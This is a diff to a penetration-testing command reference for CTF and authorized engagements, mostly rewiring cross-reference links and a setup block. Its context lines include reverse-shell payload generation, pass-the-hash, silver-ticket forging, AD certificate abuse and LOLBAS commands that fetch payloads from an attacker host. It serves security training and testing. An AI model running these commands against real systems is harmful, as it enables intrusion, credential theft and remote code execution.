@@ -1,6 +1,25 @@
 hacktheplanet — CTF / HTB / authorized-engagement command reference
 ==========================================================================
 
+Setup — your target
+++++++++++++++++++++++++++++++++++++++++
+# These files open READ-ONLY, and ~/hacktheplanet is tracked in a PUBLIC
+# repo, so typing a real IP/host/domain here and saving would publish
+# engagement data. Fill a COPY in your engagement, never this file:
+sed -e 's,<ip_address>,10.10.10.10,g' \
+    -e 's,<hostname>,target,g' \
+    -e 's,<domain>,corp.local,g' \
+    ~/hacktheplanet > "$ENGAGEMENT/hacktheplanet.filled"
+echo "10.10.10.10 target corp.local" | sudo tee -a /etc/hosts  # resolve names
+
+# Fill these tokens in your copy as you learn them (creds come later):
+#   <ip_address> <hostname> <domain> <user> <password> <your-ip>
+# <your-ip> is your attack IP -- `lhost` prints it. Edit the reference
+# itself with `htp -w`; `htp` alone stays read-only.
+# -> Target set. Now scan it ("Scanning" below).
+////////////////////////////////////////
+
+
 THE PATH — work a box top to bottom; the ports pick your branch
 ==========================================================================
   1. Scan it ("Scanning" below). Every box starts the same.
@@ -11,30 +30,25 @@ THE PATH — work a box top to bottom; the ports pick your branch
                                  3268, 5985, 3389
        - enumerate here: Windows Enumeration, Kerberos, RPC, SMB,
          WinRM, RDP, LDAP (sections below)
-       - hold ANY domain creds? -> ~/ad (run: ad)
+       - hold ANY domain creds? -> type :ad
          ad is the full attack-path reference (ADCS, delegation,
          trusts, Entra). The AD sections here are the quick version.
 
      LINUX / WEB                 ports 22, 80/443, and NOT 445/88
        - enumerate here: Web, FTP, SSH, SMTP, DNS, SNMP, NFS, Databases
-       - got a shell? STABILIZE it first -> ~/ippsec (run: ipp)
+       - got a shell? STABILIZE it first -> type :ipp
        - then climb: "Linux privilege escalation" below
 
      CLOUD creds show up         Entra/M365, AWS keys, a device-code
-       -> ~/cloud (run: cloud)
+       -> type :cloud
 
-  3. Foothold but no way up, or just stuck? -> ~/ippsec (ipp)
-  4. Code runs but AV/AMSI/AppLocker/EDR blocks you? -> ~/evasion (evade)
-  5. Need a real C2 / beacon channel? -> ~/c2 (c2)
-  6. Crashed a custom binary, want a shell? -> ~/exploitdev (xdev)
+  3. Foothold but no way up, or just stuck? -> :ipp
+  4. Code runs but AV/AMSI/AppLocker/EDR blocks you? -> :evade
+  5. Need a real C2 / beacon channel? -> :c2
+  6. Crashed a custom binary, want a shell? -> :xdev
 
-# SAFETY: `htp` opens this file READ-ONLY. ~/hacktheplanet is a TRACKED
-# file in a public repo, so filling a real IP/host/domain and saving it
-# would publish engagement data. Fill a COPY in your engagement instead:
-#   sed -e 's,<ip_address>,10.10.10.10,g' -e 's,<domain>,corp.local,g' \
-#       ~/hacktheplanet > "$ENGAGEMENT/hacktheplanet.filled"
-# Fill tokens: <ip_address> <hostname> <domain> <user> <password> <your-ip>
-# Edit the reference itself with `htp -w`.
+  JUMP without leaving nvim: type :ad :ipp :cloud :c2 :evade :xdev
+  (:htp brings you back here). Same letters as the shell openers.
 
 # Most of the corpus is NOT projected into this file. Read the rest with
 # `htpx` (~/companion), which pairs each attack with its detection:
@@ -62,7 +76,7 @@ masscan -p1-65535 <ip_address> --rate 10000 -oL masscan.txt
 
 # Run -p- in a 2nd terminal so it never blocks the scripted scan:
 sleep 300 && sudo nmap -p- --min-rate 10000 -oA <hostname>_3-disc <ip_address>
-# UDP leaks creds: SNMP(161)/DNS(53)/TFTP(69). Stuck? -> ~/ippsec (ipp).
+# UDP leaks creds: SNMP(161)/DNS(53)/TFTP(69). Stuck? -> type :ipp.
 
 echo "<ip_address> <hostname> <domain>" | sudo tee -a /etc/hosts  # vhosts
 # -> Read the ports, then jump to THE PATH's branch at the top of this file.
@@ -115,7 +129,7 @@ JWT=$(az account get-access-token --resource https://graph.microsoft.com \
 azurehound list --jwt "$JWT" -o azure.json
 # For CE you collect to a file and drag it into the upload UI (NOT `configure`
 # /`start`, which are BloodHound Enterprise). Needs CE >= 9.0.0.
-# -> Entra/M365 creds in hand? the full tenant playbook is ~/cloud (cloud).
+# -> Entra/M365 creds in hand? the full tenant playbook is :cloud.
 ////////////////////////////////////////
 
 
@@ -235,7 +249,7 @@ msfvenom -p windows/shell_reverse_tcp LHOST=<your-ip> LPORT=9001 \
 i686-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32
 gcc -m32 -fno-stack-protector -z execstack exploit.c -o exploit
 gcc -m32 -Wl,--hash-style=both exploit.c -o exploit   # add -static if libs miss
-# Crash in a CUSTOM binary -> shell? that workflow is ~/exploitdev (xdev).
+# Crash in a CUSTOM binary -> shell? that workflow is :xdev.
 ////////////////////////////////////////
 
 
@@ -245,7 +259,7 @@ Windows Enumeration
 nxc smb <ip_address> -u <user> -p <password>   # add --shares --users --pass-pol
 nxc ldap  <ip_address> -u <user> -p <password>
 nxc winrm <ip_address> -u <user> -p <password>
-# -> This is the per-port version. The full AD attack graph is ~/ad (ad).
+# -> This is the per-port version. The full AD attack graph is :ad.
 ////////////////////////////////////////
 
 
@@ -290,7 +304,7 @@ KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass <domain>/Administrat
 impacket-ticketer -nthash <NThash> -domain-sid <domain-sid> -domain <domain> -spn cifs/<hostname> Administrator
 KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass <domain>/Administrator@<hostname>
 # companion:end silver-ticket
-# -> Have a domain user? go to ~/ad (ad) for the full ticket/roast playbook.
+# -> Have a domain user? go to :ad for the full ticket/roast playbook.
 ////////////////////////////////////////
 
 
@@ -405,7 +419,7 @@ ldapsearch -x -H ldap://<ip_address> -D '<user>@<domain>' -w '<password>' \
 Active Directory — attack paths
 ++++++++++++++++++++++++++++++++++++++++
 # -> This section is the quick per-port version. The FULL attack-path
-#    reference (ESC1-16, delegation, ACL abuse, trusts, Entra) is ~/ad (ad).
+#    reference (ESC1-16, delegation, ACL abuse, trusts, Entra) is :ad.
 
 # Map the domain (`bhce` wraps the CE-ready collection):
 bhce <ip_address> <user> <password> <domain>
@@ -421,7 +435,7 @@ rusthound-ce -d <domain> -u <user>@<domain> -p <password> -i <ip_address> -z
 # apt pkg python3-ldapdomaindump; binary is bare ldapdomaindump:
 ldapdomaindump -u '<domain>\<user>' -p <password> -o loot/ldd <ip_address>
 
-# Escalation primitives (AS-REP/Kerberoast above; the rest fully in ~/ad):
+# Escalation primitives (AS-REP/Kerberoast above; the rest fully in :ad):
 certipy-ad find -u <user>@<domain> -p <password> -dc-ip <ip_address> \
   -vulnerable -stdout                                       # AD CS (ESC1-17)
 impacket-psexec <domain>/<user>@<ip_address> -hashes :<NThash>   # PtH
@@ -520,7 +534,7 @@ certipy-ad req -u <user>@<domain> -p <password> -ca <CA-name> \
     -target <ca-host> -template <vuln-template> -upn administrator@<domain>
 certipy-ad auth -pfx administrator.pfx -dc-ip <dc-ip>   # cert -> TGT + NT hash
 nxc smb <dc-ip> -u administrator -H <NThash> -d <domain>
-# -> ESC2-16 and the rest of the certificate paths are in ~/ad (ad).
+# -> ESC2-16 and the rest of the certificate paths are in :ad.
 ////////////////////////////////////////
 
 
@@ -679,7 +693,7 @@ sc create hijack binpath= "cmd /k tscon <session-id> /dest:rdp-tcp#<n>" \
 LOLBAS — living-off-the-land Windows binaries
 ++++++++++++++++++++++++++++++++++++++++
 # Signed MS binaries that download/exec (lolbas-project.github.io). Each writes
-# a 4688. Beating AppLocker/AMSI/AV, not just running code? -> ~/evasion.
+# a 4688. Beating AppLocker/AMSI/AV, not just running code? -> :evade.
 regsvr32 /s /n /u /i:http://<your-ip>/file.sct scrobj.dll
 mshta http://<your-ip>/payload.hta
 rundll32.exe shell32.dll,ShellExec_RunDLL "cmd.exe"
@@ -726,7 +740,7 @@ python3 -c 'import pty;pty.spawn("/bin/bash")'   # 1) target
 export TERM=xterm; stty rows <R> cols <C>        # 5) <R>/<C> from local stty -a
 # Blind RCE (SSTI/injection/deser)? script a pseudo-shell instead of fighting:
 #   ~/.config/offensive/templates/pseudo-shell.py   # copy to exploit/, wire it
-# Firewalled both ways? forward shell. Both cases: ~/ippsec (ipp).
+# Firewalled both ways? forward shell. Both cases: :ipp.
 
 # File transfer:
 python3 -m http.server 8000                       # serve from attacker
@@ -763,15 +777,17 @@ Reference
 # HackTricks https://book.hacktricks.xyz       (per-service deep dives)
 # PayloadsAllTheThings                         (revshells, injections)
 #
-# The other references (where to go next — see THE PATH at the top):
-#   ~/ad          (ad)     full AD & Entra attack paths (ESC1-16, trusts)
-#   ~/cloud       (cloud)  AWS / Azure / Entra attack paths
-#   ~/ippsec      (ipp)    THE METHOD: recon loop, shell stabilization, unstick
-#   ~/exploitdev  (xdev)   binary exploitation: BOF/SEH/egghunter/ROP
-#   ~/evasion     (evade)  AV/AMSI/AppLocker evasion, injection
-#   ~/c2          (c2)     C2 quick-start (Sliver / AdaptixC2)
-#   ~/companion   (htpx)   structured red<->blue corpus (source of the
-#                          `# companion:gen` blocks above)
+# The other references (type the command to jump — see THE PATH at top):
+#   :ad      full AD & Entra attack paths (ESC1-16, delegation, trusts)
+#   :cloud   AWS / Azure / Entra attack paths
+#   :ipp     THE METHOD: recon loop, shell stabilization, unsticking
+#   :xdev    binary exploitation: BOF/SEH/egghunter/ROP
+#   :evade   AV/AMSI/AppLocker evasion, process injection
+#   :c2      C2 quick-start (Sliver / AdaptixC2)
+#   :htp     back to this file
+# Not jump targets, open them from the shell:
+#   htpx                       structured red<->blue corpus (source of the
+#                              `# companion:gen` blocks above)
 #   OFFENSIVE-METHODOLOGY.md   the phase -> ATT&CK -> tool map
 #   PURPLE-TEAM.md             the blue-team mirror (detections + event IDs)
 ////////////////////////////////////////
